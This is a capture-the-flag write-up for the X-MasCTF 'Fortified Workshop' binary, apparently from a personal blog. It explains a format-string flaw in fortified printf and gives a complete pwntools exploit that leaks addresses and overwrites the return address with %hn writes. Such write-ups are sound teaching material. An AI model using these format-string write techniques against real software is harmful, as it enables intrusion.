@@ -1,0 +1,259 @@
+<!DOCTYPE html>
+<html lang="en-us">
+
+<head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script>
+    <title>
+Fortified Workshop | 0x3nigma
+</title>
+
+    <meta http-equiv="content-type" content="text/html; charset=utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="description" content="Your website description">
+
+<meta name="generator" content="Hugo 0.172.4">
+
+
+<link rel="canonical" href="http://localhost:1313/posts/fortified_workshop/" >
+
+
+
+
+<link href="/css/style.min.66302fa6c122ab7804faa4bd6465554ac4d746c25294af622826d0445b79ab94.css" rel="stylesheet">
+
+
+
+
+</head>
+
+<body>
+
+    <div class="flexWrapper">
+        <header class="headerWrapper">
+    <div class="header">
+        <div>
+            <a class="terminal" href="/">
+                <span>0x3nigma@localhost ~ $</span>
+            </a>
+        </div>
+        <input class="side-menu" type="checkbox" id="side-menu">
+        <label class="hamb" for="side-menu"><span class="hamb-line"></span></label>
+        <nav class="headerLinks">
+            <ul>
+                
+                <li>
+                    <a href="http://localhost:1313/posts/" title="" >
+                        ~/posts</a>
+                </li>
+                
+                <li>
+                    <a href="http://localhost:1313/about/" title="" >
+                        ~/about</a>
+                </li>
+                
+                <li>
+                    <a href="http://localhost:1313/categories/" title="" >
+                        ~/categories</a>
+                </li>
+                
+            </ul>
+        </nav>
+    </div>
+</header>
+
+
+        <div class="content">
+            <main class="main">
+                
+<div class="postWrapper">
+    <h1>Fortified Workshop</h1>
+    
+
+    
+    
+    
+    
+
+    
+    
+    
+    
+    
+
+    
+    
+    
+    
+    
+
+    
+    
+    
+    
+
+    
+    
+    
+    
+
+    
+    
+    
+    
+
+    
+    <section class="postMetadata">
+        <dl>
+            
+            
+            
+                
+<dt>categories</dt>
+<dd><span></span>
+    <a href="/categories/x-masctf/">X-MasCTF</a><span></span>
+    <a href="/categories/binary-exploitation/">Binary Exploitation</a></dd>
+            
+            
+                <dt>published</dt>
+                 
+                 
+                 <dd><time datetime="2026-12-19">2026-12-19</time></dd>
+            
+            
+                <dt>reading time</dt>
+                <dd>5 minutes</dd>
+            
+        </dl>
+    </section>
+    
+    <div>
+        <h3 id="prepping-the-binary">Prepping the binary</h3>
+<p>We see that we are given a custom <code>libc.so.6</code> and <code>ld-linux-x86-64.so.2</code> file. So I first patched the binary to use these files
+instead of using my default system files using :</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sh" data-lang="sh"><span style="display:flex;"><span>patchelf --set-interpreter <span style="color:#e6db74">&#34;</span>$PWD<span style="color:#e6db74">/ld-linux-x86-64.so.2&#34;</span> workshop
+</span></span><span style="display:flex;"><span>patchelf --set-rpath <span style="color:#e6db74">&#39;$ORIGIN&#39;</span> workshop
+</span></span></code></pre></div><h3 id="checking-the-protections">Checking the protections</h3>
+<p>Checking the protections in the binary using</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-sh" data-lang="sh"><span style="display:flex;"><span>pwn checksec ./workshop
+</span></span></code></pre></div><p>reveals that all the modern protections are turned by default:</p>
+<p><img src="/Images/for.png" alt="alt"></p>
+<ul>
+<li>So as we can see that the binary has stack canary turned on which means stack overflow is going to be a problem for us.</li>
+<li>Also the binary is compiled with FULL RELRO which means overwriting the GOT table and .fini_array sections is out of the
+question.</li>
+<li>Also NX is turned on which means that we cannot inject shellcode into the binary for arbitrary code execution.</li>
+<li>Also PIE is enabled which means we don&rsquo;t know the runtime address of the binary.</li>
+<li>FORTIFY is turned on , and also the challenge name contains that so that maybe something we can work with.</li>
+</ul>
+<h3 id="testing-random-strings">Testing random strings:</h3>
+<p><img src="/Images/fortify2.png" alt="alt"></p>
+<p>From the output above we establish 2 things:</p>
+<ul>
+<li>We have a format string vulnerability.</li>
+<li>We can observe that sequential argument access is allowed, whereas positional argument access with gaps is rejected. This is due to the additional format-string validation performed by fortified printf (__printf_chk) under _FORTIFY_SOURCE.</li>
+</ul>
+<h3 id="deep-diving-into-the-binary">Deep Diving into the binary:</h3>
+<p>Reversing the binary in Ghidra :</p>
+<p><img src="/Images/fortify3.png" alt="alt"></p>
+<p>We can see that the program requests a memory region with RW permissions enabled and stores the string entered by the client there.
+Then it removes the W permission from that region of memory thus making it read only. and then prints that string present there as a format string using the <code>__printf_chk</code> function and that&rsquo;s where the vulnerability arises. Going over the code of <code>__printf_chk</code> we can see that :</p>
+<p><img src="/Images/fortify4.png" alt="alt"></p>
+<p><code>__printf_chk</code> allows <code>%n</code> modifiers if the format string is present in read-only memory and in our case it does so that means we can do arbitrary write using the format string vulnerability.</p>
+<p>Also there is this function called <code>deliver_nice_list</code> that prints the flag. Which means we have to redirect execution to this
+function.</p>
+<h3 id="exploitation">Exploitation:</h3>
+<p>My plan is as follows :</p>
+<ul>
+<li>To leak the runtime base address of the binary so that we can know the address of <code>deliver_nice_list</code> during runtime.</li>
+<li>Then we will leak the stack address where the return address of the current frame is stored.</li>
+<li>Overwrite the return address with the address of the <code>deliver_nice_list</code> using the format string vulnerability.</li>
+</ul>
+<p>To get the various leaks , I leaked the entire stack using many sequential <code>%p</code>s and then compared the given output addresses
+to see if any of them leaked the runtime address of the binary and any kind of stack address using gdb.
+From the output I found 2 interesting values, the 71st leaked address gave us the runtime address of the <code>deliver_nice_list</code> function and the 76th address gives us a stack address that is always 0x110 above the address where the return address is stored.</p>
+<p>So now that we have 2 addresses we can proceed to the 3rd stage of our exploit. Since we have already exhausted our first shot , we have remaining 7 which means that we can leverage these to write parts of the address at a time instead of all at once.
+I thought of going with writing 2 bytes at a time.</p>
+<p>I achived it through this :</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">write_2bytes</span>(target, value):
+</span></span><span style="display:flex;"><span>    width <span style="color:#f92672">=</span> (value <span style="color:#f92672">-</span> <span style="color:#ae81ff">9</span>) <span style="color:#f92672">&amp;</span> <span style="color:#ae81ff">0xffff</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> width <span style="color:#f92672">==</span> <span style="color:#ae81ff">0</span>:
+</span></span><span style="display:flex;"><span>        width <span style="color:#f92672">=</span> <span style="color:#ae81ff">65536</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    fmt <span style="color:#f92672">=</span> <span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;%</span><span style="color:#e6db74">{</span>width<span style="color:#e6db74">}</span><span style="color:#e6db74">c&#34;</span><span style="color:#f92672">.</span>encode() <span style="color:#f92672">+</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;</span><span style="color:#e6db74">%c</span><span style="color:#e6db74">&#34;</span> <span style="color:#f92672">*</span> <span style="color:#ae81ff">9</span> <span style="color:#f92672">+</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;%hn&#34;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">return</span> fmt<span style="color:#f92672">.</span>ljust(<span style="color:#ae81ff">32</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;A&#34;</span>) <span style="color:#f92672">+</span> p64(target)
+</span></span></code></pre></div><p>I put the target address at the last instead of at the first since the null bytes in the address prematurely terminated the format string.
+Then I analysed the stack layout and found that the first 8-byte chunk of the input buffer corresponds to variadic argument 7. Since the fmt-string is padded to 32 bytes i.e 4 8-byte chunks ; the appended target address occupies variadic argument 11 (7 + (32 / 8)).
+The <code>%hn</code> specifier then writes the lower 16 bits of the number of characters printed so far to the address stored in that argument. The width is calculated as <code>(value - 9) &amp; 0xffff</code> to account for the 9 %c conversions, each contributing one character to the output count.</p>
+<p>Then we looped over the the address of the <code>deliver_nice_list</code> func and wrote 2 bytes of it to the stack address containing the return address. This requires only 4 shots. For the left 3 shots we just send an empty line.</p>
+<p>Here is the entire code :</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">from</span> pwn <span style="color:#f92672">import</span> <span style="color:#f92672">*</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>elf <span style="color:#f92672">=</span> ELF(<span style="color:#e6db74">&#34;./workshop&#34;</span>, checksec<span style="color:#f92672">=</span><span style="color:#66d9ef">False</span>)
+</span></span><span style="display:flex;"><span>context<span style="color:#f92672">.</span>binary <span style="color:#f92672">=</span> elf
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">write_2bytes</span>(target, value):
+</span></span><span style="display:flex;"><span>    width <span style="color:#f92672">=</span> (value <span style="color:#f92672">-</span> <span style="color:#ae81ff">9</span>) <span style="color:#f92672">&amp;</span> <span style="color:#ae81ff">0xffff</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> width <span style="color:#f92672">==</span> <span style="color:#ae81ff">0</span>:
+</span></span><span style="display:flex;"><span>        width <span style="color:#f92672">=</span> <span style="color:#ae81ff">65536</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    fmt <span style="color:#f92672">=</span> <span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;%</span><span style="color:#e6db74">{</span>width<span style="color:#e6db74">}</span><span style="color:#e6db74">c&#34;</span><span style="color:#f92672">.</span>encode() <span style="color:#f92672">+</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;</span><span style="color:#e6db74">%c</span><span style="color:#e6db74">&#34;</span> <span style="color:#f92672">*</span> <span style="color:#ae81ff">9</span> <span style="color:#f92672">+</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;%hn&#34;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">return</span> fmt<span style="color:#f92672">.</span>ljust(<span style="color:#ae81ff">32</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;A&#34;</span>) <span style="color:#f92672">+</span> p64(target)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">write_qword</span>(p, target, value):
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">for</span> i <span style="color:#f92672">in</span> range(<span style="color:#ae81ff">4</span>):
+</span></span><span style="display:flex;"><span>        halfword <span style="color:#f92672">=</span> (value <span style="color:#f92672">&gt;&gt;</span> (<span style="color:#ae81ff">16</span> <span style="color:#f92672">*</span> i)) <span style="color:#f92672">&amp;</span> <span style="color:#ae81ff">0xffff</span>
+</span></span><span style="display:flex;"><span>        payload <span style="color:#f92672">=</span> write_2bytes(target <span style="color:#f92672">+</span> <span style="color:#ae81ff">2</span> <span style="color:#f92672">*</span> i, halfword)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>        p<span style="color:#f92672">.</span>sendline(payload)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>        <span style="color:#75715e"># Synchronize with the next shot.</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">if</span> i <span style="color:#f92672">&lt;</span> <span style="color:#ae81ff">3</span>:
+</span></span><span style="display:flex;"><span>            p<span style="color:#f92672">.</span>recvuntil(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;[shot </span><span style="color:#e6db74">{</span>i <span style="color:#f92672">+</span> <span style="color:#ae81ff">2</span><span style="color:#e6db74">}</span><span style="color:#e6db74">] &gt; &#34;</span><span style="color:#f92672">.</span>encode())
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    log<span style="color:#f92672">.</span>success(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;Wrote </span><span style="color:#e6db74">{</span>hex(value)<span style="color:#e6db74">}</span><span style="color:#e6db74"> to </span><span style="color:#e6db74">{</span>hex(target)<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>SAVED_RIP_STACK_OFFSET <span style="color:#f92672">=</span> <span style="color:#ae81ff">0x110</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>p <span style="color:#f92672">=</span> remote(<span style="color:#e6db74">&#34;workshop.samurai.nu&#34;</span>, <span style="color:#ae81ff">1337</span>) 
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>recvuntil(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;[shot 0] &gt; &#34;</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Leaking the majority of the stack</span>
+</span></span><span style="display:flex;"><span>payload <span style="color:#f92672">=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;%p.&#34;</span> <span style="color:#f92672">*</span> <span style="color:#ae81ff">150</span> 
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>sendline(payload)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>output <span style="color:#f92672">=</span> p<span style="color:#f92672">.</span>recvuntil(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;[shot 1] &gt; &#34;</span>, drop<span style="color:#f92672">=</span><span style="color:#66d9ef">True</span>)<span style="color:#f92672">.</span>decode()
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Getting the leaks</span>
+</span></span><span style="display:flex;"><span>deliver_nice_list_addr <span style="color:#f92672">=</span> int(output<span style="color:#f92672">.</span>split(<span style="color:#e6db74">&#34;.&#34;</span>)[<span style="color:#ae81ff">70</span>], <span style="color:#ae81ff">16</span>)
+</span></span><span style="display:flex;"><span>rip_addr <span style="color:#f92672">=</span> int(output<span style="color:#f92672">.</span>split(<span style="color:#e6db74">&#34;.&#34;</span>)[<span style="color:#ae81ff">75</span>], <span style="color:#ae81ff">16</span>) <span style="color:#f92672">-</span> SAVED_RIP_STACK_OFFSET
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>write_qword(p, rip_addr, deliver_nice_list_addr)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">for</span> shot <span style="color:#f92672">in</span> range(<span style="color:#ae81ff">5</span>, <span style="color:#ae81ff">8</span>):
+</span></span><span style="display:flex;"><span>    p<span style="color:#f92672">.</span>sendlineafter(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;[shot </span><span style="color:#e6db74">{</span>shot<span style="color:#e6db74">}</span><span style="color:#e6db74">] &gt; &#34;</span><span style="color:#f92672">.</span>encode(), <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;&#34;</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>interactive()
+</span></span></code></pre></div><p>Running the above gives the flag :</p>
+<p><img src="/Images/fortify5.png" alt="alt"></p>
+
+    </div>
+</div>
+
+            </main>
+        </div>
+
+
+        <footer class="footer">
+    
+        <span>
+            © 2026 0x3nigma, Built with
+            <a href="https://gohugo.io" class="footerLink">Hugo</a> and
+            <a href="https://github.com/LordMathis/hugo-theme-nightfall" class="footerLink">Nightfall</a> theme
+        </span>
+    
+</footer>
+    </div>
+
+</body>
+
+</html>
